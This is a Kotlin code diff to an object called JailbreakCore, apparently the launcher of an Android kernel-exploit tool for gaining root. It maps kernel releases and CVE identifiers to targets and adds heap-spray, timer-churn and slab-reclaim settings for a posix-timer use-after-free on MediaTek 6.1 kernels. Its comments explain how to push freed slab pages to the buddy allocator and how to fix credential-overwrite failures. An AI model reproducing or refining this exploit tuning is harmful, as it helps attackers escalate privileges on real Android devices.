@@ -99,11 +99,15 @@ object JailbreakCore {
         else -> null
     }
 
-    fun kmiFor(kind: String, release: String): String = when (kind) {
-        "CVE61" -> "android14-6.1"
-        "CVE6689", "CVE66118", "CVE66127" -> "android15-6.6"
-        "CVE61821" -> "android17-6.18"
-        else -> "android16-6.12"
+    fun kmiFor(kind: String, release: String): String {
+        val m = Regex("""(\d+\.\d+)\.\d+-android(\d+)""").find(release)
+        if (m != null) return "android${m.groupValues[2]}-${m.groupValues[1]}"
+        return when (kind) {
+            "CVE61" -> "android14-6.1"
+            "CVE6689", "CVE66118", "CVE66127" -> "android15-6.6"
+            "CVE61821" -> "android17-6.18"
+            else -> "android16-6.12"
+        }
     }
 
     fun isGateKernel(kind: String, release: String): Boolean =
@@ -294,10 +298,15 @@ object JailbreakCore {
             "PYB110_SAFE_MODE=${if (cfg.safeModeModules) "1" else "0"}"
         )
 
-        // Inject dynamic profile environment if profile is available
+        // Inject dynamic profile environment if profile is available AND the
+        // release doesn't already have a hardcoded C profile.  Old binaries
+        // check the dynamic path first; if PYB110_DYNAMIC_PROFILE=1 is set,
+        // the buggy old dynamic code runs instead of the correct hardcoded
+        // path, causing 100% FAIL=cred on devices that should work fine.
         val dynProfile = DynamicProfileManager.lookup(cfg.release)
+        val hasHardcoded = PROFILE_BY_RELEASE.containsKey(cfg.release)
         if (dynProfile != null) {
-            baseEnv.add("PYB110_DYNAMIC_PROFILE=1")
+            if (!hasHardcoded) baseEnv.add("PYB110_DYNAMIC_PROFILE=1")
             baseEnv.add("PYB110_PROFILE_MODEL=${dynProfile.model}")
             baseEnv.add("PYB110_PROFILE_ENGINE=${dynProfile.engine}")
             baseEnv.add("PYB110_TIMER_SITE=${dynProfile.timerSite}")
@@ -325,6 +334,22 @@ object JailbreakCore {
                 "SHARK_PREFILL_TIMERS=4096",
                 "SHARK_SPRAY_MAX_ROUNDS=6",
                 "SHARK_CHASE_MAX_ROUNDS=10"
+            ))
+        }
+
+        // MediaTek 6.1 kernels lack SLUB cache merging for posix_timers_cache.
+        // Page-level spray needs aggressive memory pressure + churn to push
+        // freed timer slab pages to buddy before rb_erase completes.
+        if (cfg.kind == "CVE61" && !baseEnv.any { it.startsWith("SHARK_RECLAIM_RETRY=") }) {
+            baseEnv.addAll(listOf(
+                "SHARK_RECLAIM_RETRY=1",
+                "SHARK_CHURN_MAX=12",
+                "SHARK_CHURN_TIMERS=16384",
+                "SHARK_CHURN_ROUND_MS=200",
+                "SHARK_PREFILL_TIMERS=4096",
+                "SHARK_SPRAY_MAX_ROUNDS=6",
+                "SHARK_WAIT_FREE_MS=8000",
+                "SHARK_SPIN_COUNT=50000000"
             ))
         }
 
